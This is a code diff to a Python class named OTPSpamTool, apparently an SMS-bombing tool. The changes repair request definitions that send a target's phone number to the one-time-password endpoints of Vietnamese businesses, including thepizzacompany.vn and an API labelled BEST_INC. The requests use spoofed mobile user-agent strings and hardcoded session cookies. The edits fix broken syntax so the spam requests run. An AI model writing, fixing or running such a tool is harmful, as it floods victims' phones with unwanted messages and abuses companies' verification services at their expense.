@@ -381,9 +381,11 @@ class OTPSpamTool:
                   'user-agent': 'Mozilla/5.0 (Linux; Android 6.0; Nexus 5 Build/MRA58N) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/136.0.0.0 Mobile Safari/537.36',
                 },
             json={
-                  'username': f'{sdt},
+                  'username': sdt,
+                },
             data={
-                  'username': f'{sdt},
+                  'username': sdt,
+                },
             params={
                   'platform': 'web',
                   'ui': '012021',
@@ -417,7 +419,7 @@ class OTPSpamTool:
                   'Accept-Encoding': 'gzip, deflate, br',
                   'Accept-Language': 'vi-VN,vi;q=0.9,en-US;q=0.8,en;q=0.7',
                 },
-            data='{",
+            data='{"phoneNumber":"sdt","verificationCodeType":1}'.replace("sdt", sdt),
             api_name="BEST_INC"
         )
 
@@ -427,7 +429,6 @@ class OTPSpamTool:
             method="POST",
             headers={
                   'Host': 'thepizzacompany.vn',
-                  # 'content-length': '199',
                   'accept': '*/*',
                   'x-requested-with': 'XMLHttpRequest',
                   'user-agent': 'Mozilla/5.0 (Linux; Android 8.1.0; Redmi 5A Build/OPM1.171019.026) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/114.0.5735.130 Mobile Safari/537.36',
@@ -437,7 +438,6 @@ class OTPSpamTool:
                   'sec-fetch-mode': 'cors',
                   'sec-fetch-dest': 'empty',
                   'referer': 'https://thepizzacompany.vn/Otp',
-                  # 'accept-encoding': 'gzip, deflate, br',
                   'accept-language': 'vi-VN,vi;q=0.9,en-US;q=0.8,en;q=0.7',
                 },
             cookies={
@@ -452,7 +452,8 @@ class OTPSpamTool:
                   '.Nop.TempData': 'CfDJ8Cl_WAA5AJ9Ml4vmCZFOjMdhAs4Uj_AWcS9nus5bsNq7oJeUYXskCpd7NOOmUhHC6O5SoOmOuoB3SPldKVFXv1Vb_1P3Dt9jKaGFxsnoiu6YyCICvW4HiUNIz8FLPxXRz1gRZofRDec2--_PkEYAHM914UlVbGNyajdpimnWw70-wpCHoT5hmruwLhFMTe_qew',
                 },
             data={
-                  'phone': f'{sdt},
+                  'phone': sdt,
+                },
             api_name="PIZZACOMPANY"
         )
 
